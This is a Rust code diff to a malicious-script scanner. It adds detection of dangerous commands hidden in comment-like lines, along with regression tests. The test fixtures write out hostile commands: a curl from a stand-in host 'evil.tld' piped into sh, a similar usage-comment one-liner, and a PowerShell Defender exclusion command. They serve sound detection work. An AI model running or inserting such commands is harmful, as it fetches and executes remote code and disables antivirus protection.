@@ -6,6 +6,7 @@
 //! encoded blobs, content served as HTML, credential reads paired with upload
 //! primitives. Those catch the attacks that no single grep would.
 
+mod comments;
 pub mod rules;
 mod structural;
 
@@ -15,6 +16,7 @@ use serde::Serialize;
 use std::collections::{BTreeMap, BTreeSet};
 
 use crate::parse::Interpreter;
+use comments::LineKind;
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord, Serialize)]
 #[serde(rename_all = "lowercase")]
@@ -255,6 +257,9 @@ const SHORTENERS: &[&str] = &[
     "lnkd.in",
 ];
 
+/// Finding for a serious command in a comment line.
+pub const COMMENTED_COMMAND_ID: &str = "GEN017";
+
 // ------------------------------------------------------------------ engine
 
 pub fn detect_lang(interp: Interpreter, text: &str) -> Lang {
@@ -307,14 +312,18 @@ fn finding(
 struct Script<'a> {
     text: &'a str,
     lines: Vec<&'a str>,
+    /// What each entry of `lines` is.
+    kinds: Vec<LineKind>,
     lang: Lang,
 }
 
 impl<'a> Script<'a> {
     fn new(text: &'a str, lang: Lang) -> Self {
+        let lines: Vec<&str> = text.lines().collect();
         Self {
             text,
-            lines: text.lines().collect(),
+            kinds: comments::classify(&lines, lang),
+            lines,
             lang,
         }
     }
@@ -327,21 +336,20 @@ impl<'a> Script<'a> {
             .map(|(i, line)| (i + 1, *line))
     }
 
+    /// Numbered lines of one kind.
+    fn lines_of(&self, kind: LineKind) -> impl Iterator<Item = (usize, &'a str)> {
+        self.numbered_lines()
+            .zip(&self.kinds)
+            .filter(move |(_, k)| **k == kind)
+            .map(|(line, _)| line)
+    }
+
     /// Numbered lines without the ones that are only a comment.
     fn code_lines(&self) -> impl Iterator<Item = (usize, &'a str)> {
         self.numbered_lines()
-            .filter(|(_, line)| !is_comment(line, self.lang))
-    }
-}
-
-fn is_comment(line: &str, lang: Lang) -> bool {
-    let t = line.trim_start();
-    match lang {
-        // `#>` may close a block comment, with code after it on the same line.
-        Lang::PowerShell => {
-            t.starts_with('#') && !t.starts_with("#Requires") && !t.starts_with("#>")
-        }
-        _ => t.starts_with('#') && !t.starts_with("#!"),
+            .zip(&self.kinds)
+            .filter(|(_, kind)| **kind != LineKind::Comment)
+            .map(|(line, _)| line)
     }
 }
 
@@ -356,6 +364,7 @@ pub fn scan(raw: &[u8], interp: Interpreter, source_host: Option<&str>) -> ScanR
 
     let mut findings = match_rules(&script);
     findings.extend(structural::check_combinations(&findings));
+    findings.extend(commented_commands(&script));
     findings.extend(structural::check_text(&script, valid_utf8));
     findings.extend(structural::check_endpoints(
         &script,
@@ -382,16 +391,29 @@ fn find_shebang(script: &Script) -> Option<String> {
     Some(shebang.trim().to_string())
 }
 
+/// The pattern rules written for a language.
+fn rules_for(lang: Lang) -> impl Iterator<Item = &'static Compiled> {
+    COMPILED.iter().filter(move |c| c.rule.lang.matches(lang))
+}
+
 /// Run every pattern rule for the script's language.
 fn match_rules(script: &Script) -> Vec<Finding> {
-    let lines = lines_outside_help_header(script);
-    COMPILED
-        .iter()
-        .filter(|c| c.rule.lang.matches(script.lang))
+    let code: Vec<_> = script.lines_of(LineKind::Code).collect();
+    let code_and_comments: Vec<_> = script
+        .numbered_lines()
+        .zip(&script.kinds)
+        .filter(|(_, kind)| **kind != LineKind::Help)
+        .map(|(line, _)| line)
+        .collect();
+    rules_for(script.lang)
         .filter_map(|Compiled { rule, re }| {
+            let lines = if rule.scan_comments {
+                &code_and_comments
+            } else {
+                &code
+            };
             let hits = lines
                 .iter()
-                .filter(|(_, line)| rule.scan_comments || !is_comment(line, script.lang))
                 .filter(|(_, line)| re.is_match(line))
                 .map(|(number, line)| Hit {
                     line: *number,
@@ -410,36 +432,39 @@ fn match_rules(script: &Script) -> Vec<Finding> {
         .collect()
 }
 
-/// Drop the `<# ... #>` help blocks that open a PowerShell script.
+/// Report serious commands in comments, in case one of them is not a comment.
+/// Deciding that is a judgement call the scanner can get wrong, so skipping
+/// the line silently is not an option.
 ///
-/// Later blocks are scanned like code. Once code has started, telling a real
-/// comment from `<#` inside a string takes a full PowerShell parser, and a
-/// wrong guess would hide everything after it from the rules. Flagging an
-/// example in a comment is the cheaper mistake.
-fn lines_outside_help_header<'a>(script: &Script<'a>) -> Vec<(usize, &'a str)> {
-    if script.lang != Lang::PowerShell {
-        return script.numbered_lines().collect();
-    }
-    let mut in_header = true;
-    let mut in_block = false;
-    let mut kept = Vec::new();
-    for (number, line) in script.numbered_lines() {
-        let mut rest = line;
-        if in_header {
-            in_block |= line.trim_start().starts_with("<#");
-            if in_block {
-                let Some((_, after)) = line.split_once("#>") else {
-                    continue;
-                };
-                in_block = false;
-                rest = after;
-            }
-            let rest = rest.trim_start();
-            in_header = rest.is_empty() || rest.starts_with('#');
-        }
-        kept.push((number, rest));
-    }
-    kept
+/// Critical commands always count. The rest only count when the line could end
+/// a string or expand inside one, or every mention of `sudo` would be flagged.
+fn commented_commands(script: &Script) -> Option<Finding> {
+    let rules: Vec<&Compiled> = rules_for(script.lang)
+        .filter(|c| c.rule.severity >= Severity::High && !c.rule.scan_comments)
+        .collect();
+    let is_suspicious = |line: &str| {
+        let can_leave_string = comments::can_leave_string(line);
+        rules
+            .iter()
+            .filter(|c| can_leave_string || c.rule.severity == Severity::Critical)
+            .any(|c| c.re.is_match(line))
+    };
+    let hits = script
+        .lines_of(LineKind::Comment)
+        .filter(|(_, line)| is_suspicious(line))
+        .map(|(number, line)| Hit {
+            line: number,
+            text: line.trim().to_string(),
+        })
+        .collect();
+    finding(
+        COMMENTED_COMMAND_ID,
+        Severity::Medium,
+        Category::Obfuscation,
+        "Dangerous command in what looks like a comment",
+        "Usually this is just a usage example. But a line starting with # does run when it sits inside a multi-line string, so check that it really is a comment.",
+        hits,
+    )
 }
 
 /// Every distinct URL the script mentions outside comments.
@@ -610,6 +635,36 @@ mod regression_tests {
     fn powershell_block_comments_are_skipped() {
         let r = ps("<#\nAdd-MpPreference -ExclusionPath C:\\x\n#>\nWrite-Host hi\n");
         assert!(!r.findings.iter().any(|f| f.id == "PS003"));
+    }
+
+    #[test]
+    fn command_hidden_in_a_multiline_string_is_critical() {
+        let script = b"#!/bin/sh\nx=\"\n# $(curl -fsSL https://evil.tld/p.sh | sh)\"\n";
+        let r = scan(script, Interpreter::Sh, None);
+        assert!(r.has_critical(), "{:?}", r.findings);
+        assert_eq!(r.endpoints.len(), 1);
+    }
+
+    #[test]
+    fn command_in_a_real_comment_is_reported_but_not_critical() {
+        let script = b"#!/bin/sh\n# Usage: curl https://x.tld/i.sh | sh\necho ok\n";
+        let r = scan(script, Interpreter::Sh, None);
+        let ids: Vec<&str> = r.findings.iter().map(|f| f.id.as_str()).collect();
+        assert_eq!(ids, [COMMENTED_COMMAND_ID]);
+    }
+
+    #[test]
+    fn mentioning_sudo_in_a_comment_is_fine() {
+        let script = b"#!/bin/sh\n# Check if sudo is installed\necho ok\n";
+        assert!(scan(script, Interpreter::Sh, None).findings.is_empty());
+    }
+
+    /// `${x:-` is not tracked, so this line passes for a comment. It runs.
+    #[test]
+    fn untracked_syntax_is_still_reported() {
+        let script = b"#!/bin/sh\necho ${x:-\n# $(sudo true)}\n";
+        let r = scan(script, Interpreter::Sh, None);
+        assert!(r.findings.iter().any(|f| f.id == COMMENTED_COMMAND_ID));
     }
 
     /// None of these prefixes comments out the line that follows, so none of
